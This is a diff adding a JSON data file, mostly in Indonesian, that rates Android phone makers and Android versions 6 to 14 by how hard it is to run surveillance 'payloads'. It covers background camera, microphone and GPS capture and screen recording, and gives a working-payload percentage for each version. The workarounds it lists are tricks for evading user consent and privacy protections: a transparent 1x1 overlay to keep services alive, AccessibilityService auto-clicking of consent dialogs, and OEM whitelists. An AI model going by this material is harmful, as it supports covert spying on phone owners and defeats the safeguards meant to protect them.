+        "Battery saver exception"
+      ]
+    },
+    "vivo": {
+      "name": "Vivo (FuntouchOS)",
+      "severity": "very_hard",
+      "issues": [
+        "Sama dengan Oppo — background block sangat agresif",
+        "FuntouchOS punya permission tambahan 'Background activity' yang harus di-enable",
+        "GPS tracking di background hampir tidak mungkin tanpa whitelist"
+      ],
+      "solutions": [
+        "Sama dengan Oppo"
+      ]
+    },
+    "huawei": {
+      "name": "Huawei (EMUI/HarmonyOS — NO GMS)",
+      "severity": "very_hard",
+      "issues": [
+        "NO Google Play Services — FusedLocationProviderClient tidak tersedia",
+        "FCM tidak bekerja — butuh HMS (Huawei Mobile Services) untuk push notification",
+        "Camera2 API terbatas — beberapa model block Camera2 untuk non-system app",
+        "AppGallery required untuk install — sideloading makin susah",
+        "HarmonyOS makin tutup akses untuk non-system apps"
+      ],
+      "solutions": [
+        "Fallback LocationManager untuk GPS",
+        "Huawei-specific HMS integration untuk push",
+        "Battery optimization exemption"
+      ]
+    },
+    "infinix": {
+      "name": "Infinix/Techno (XOS)",
+      "severity": "medium",
+      "issues": [
+        "WebView di overlay TIDAK RENDER tanpa LAYER_TYPE_HARDWARE — ini fix critical!",
+        "GPS fix lambat — bisa 30+ detik untuk first fix",
+        "WiFi scan kadang kosong tanpa alasan jelas",
+        "RAM management agresif — service sering di-kill"
+      ],
+      "solutions": [
+        "wv.setLayerType(View.LAYER_TYPE_HARDWARE, null) untuk WebView overlay",
+        "ForegroundKeepAliveService sangat penting",
+        "Overlay transparan 1x1 keep service alive"
+      ]
+    },
+    "google": {
+      "name": "Google Pixel (Stock Android)",
+      "severity": "easy",
+      "issues": [
+        "Stock Android — compliance ketat dengan Google API",
+        "Privacy indicator (hijau untuk camera/mic, biru untuk location) di Android 12+",
+        "MediaProjection consent dialog standard"
+      ],
+      "solutions": [
+        "Standard permission flow works",
+        "AccessibilityService auto-click works untuk dialogs"
+      ]
+    },
+    "realme": {
+      "name": "Realme (RealmeUI)",
+      "severity": "hard",
+      "issues": [
+        "Mirip ColorOS (RealmeUI turunan ColorOS)",
+        "Background camera/mic block agresif",
+        "Floating windows permission terpisah"
+      ],
+      "solutions": [
+        "Sama dengan Oppo — overlay + whitelist + battery exemption"
+      ]
+    }
+  },
+  "android_version_summary": {
+    "6_7": {
+      "label": "Android 6-7 (Marshmallow-Nougat)",
+      "assessment": "MUDAH — hampir semua payload jalan tanpa hambatan berarti",
+      "limitations": [
+        "Runtime permissions (introduced in 6) — user bisa tolak",
+        "StopService via startService() masih bisa"
+      ],
+      "working_payloads_percentage": 95
+    },
+    "8_9": {
+      "label": "Android 8-9 (Oreo-Pie)",
+      "assessment": "SEDANG — foreground services mulai wajib, overlay mulai dibatasi",
+      "limitations": [
+        "Background execution limits — foreground service WAJIB",
+        "TYPE_APPLICATION_OVERLAY wajib (bukan TYPE_SYSTEM_OVERLAY)",
+        "getConfiguredNetworks() no longer returns passwords"
+      ],
+      "working_payloads_percentage": 87
+    },
+    "10_11": {
+      "label": "Android 10-11",
+      "assessment": "SULIT — Scoped Storage, background location terbatas, package visibility",
+      "limitations": [
+        "Scoped Storage — file access terbatas",
+        "MANAGE_EXTERNAL_STORAGE wajib (API 30+)",
+        "BACKGROUND_LOCATION permission terpisah",
+        "FOREGROUND_SERVICE_TYPE wajib di manifest",
+        "IMEI blocked (API 29+)"
+      ],
+      "working_payloads_percentage": 75
+    },
+    "12": {
+      "label": "Android 12",
+      "assessment": "SANGAT SULIT — privacy indicator, notification shade block, background service makin ketat",
+      "limitations": [
+        "Privacy indicator (camera hijau, mic hijau, location biru)",
+        "ACTION_CLOSE_SYSTEM_DIALOGS blocked untuk non-system apps",
+        "SMS broadcast hanya untuk default SMS app",
+        "Overlay transparan WAJIB untuk background camera/mic/location",
+        "Camera/mic privacy toggles di Quick Settings"
+      ],
+      "working_payloads_percentage": 62
+    },
+    "13": {
+      "label": "Android 13",
+      "assessment": "SANGAT SULIT — POST_NOTIFICATIONS wajib, privacy makin ketat",
+      "limitations": [
+        "POST_NOTIFICATIONS runtime permission — WAJIB untuk semua foreground service",
+        "RECEIVER_EXPORTED/RECEIVER_NOT_EXPORTED wajib",
+        "Photo Picker mengubah cara akses media"
+      ],
+      "working_payloads_percentage": 55
+    },
+    "14": {
+      "label": "Android 14",
+      "assessment": "EKSTRIM — background camera/mic sangat ketat, FOREGROUND_SERVICE_TYPE_SPECIAL_USE",
+      "limitations": [
+        "FOREGROUND_SERVICE_TYPE_SPECIAL_USE wajib untuk non-standard foreground types",
+        "SurfaceView WAJIB di Camera2 capture session",
+        "MediaProjection background sangat terbatas",
+        "Background location hampir impossible tanpa whitelist OEM",
+        "Device Admin makin terbatas"
+      ],
+      "working_payloads_percentage": 42
+    }
+  }
+}
